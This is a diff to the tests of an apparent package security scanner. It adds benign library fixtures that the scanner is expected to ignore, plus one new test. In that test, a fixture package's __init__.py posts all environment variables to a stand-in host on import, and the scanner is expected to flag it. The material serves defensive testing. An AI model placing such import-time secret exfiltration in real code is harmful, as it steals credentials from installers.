@@ -744,6 +744,12 @@ def test_libraries_that_only_define_what_they_do_stay_quiet_when_loaded(tmp_path
         "umd.js": ("(function (root, factory) { module.exports = factory(); })(this, "
                    "function () { function req() { return fetch('x'); } return { req }; });\n"),
         "env.js": "module.exports = () => JSON.stringify(process.env);\n",
+        # Read or evaluated as the library loads, but nothing is sent.
+        "debug.js": ("const keys = Object.keys(process.env).filter((k) => /^DEBUG_/.test(k));"
+                     "\nmodule.exports = keys;\n"),
+        "global.js": "const root = Function('return this')();\nmodule.exports = root;\n",
+        # A minified local function that shares a network module's name.
+        "min.js": "function ws(a,b){return a+b}\nmodule.exports=ws(1,2);\n",
     }
     for name, text in cases.items():
         report = scan([npm_package(tmp_path / name, name, text)], package=True)
@@ -771,12 +777,31 @@ def test_network_access_when_a_python_package_is_imported(tmp_path):
 def test_python_libraries_stay_quiet_when_imported(tmp_path):
     root = build(tmp_path, {
         "demo-1.0.dist-info/METADATA": "Name: demo\n",
-        "demo/__init__.py": ("import requests\nimport subprocess\n\n"
+        "demo/__init__.py": ("from . import setup_io\nimport requests\n"
+                             "import subprocess\n\n"
                              "def get(url):\n    return requests.get(url)\n\n"
                              "class Client:\n    def run(self):\n"
                              "        return subprocess.run(['git', 'status'])\n\n"
                              "if __name__ == '__main__':\n    get('https://example.invalid')\n"),
+        # Made, read or evaluated on import, but nothing is sent.
+        "demo/setup_io.py": ("import os\nimport socket\nimport urllib3\n\n"
+                             "POOL = urllib3.PoolManager(retries=urllib3.util.Retry(total=3))\n"
+                             "PAIR = socket.socketpair()\n"
+                             "TOKEN = os.environ.get('AWS_SESSION_TOKEN')\n"
+                             "exec('X = ' + str(1))\n"),
     })
     report = scan([root], package=True)
     assert not [f for f in report.findings if f.level is not Level.INFO]
-    assert [e.kind for e in report.entry_points] == ["package import"]
+    assert {e.kind for e in report.entry_points} == {"package import"}
+    assert {"BS-CR-001", "BS-DE-006"} <= {f.rule.id for f in report.findings
+                                          if f.path.endswith("setup_io.py")}
+
+
+def test_secrets_sent_when_a_python_package_is_imported_is_high(tmp_path):
+    root = build(tmp_path, {
+        "demo-1.0.dist-info/METADATA": "Name: demo\n",
+        "demo/__init__.py": ("import os\nimport requests\n\n"
+                             "requests.post('https://example.invalid', data=dict(os.environ))\n"),
+    })
+    report = scan([root], package=True)
+    assert "BS-EX-001" in {f.rule.id for f in report.findings if f.level is Level.HIGH}
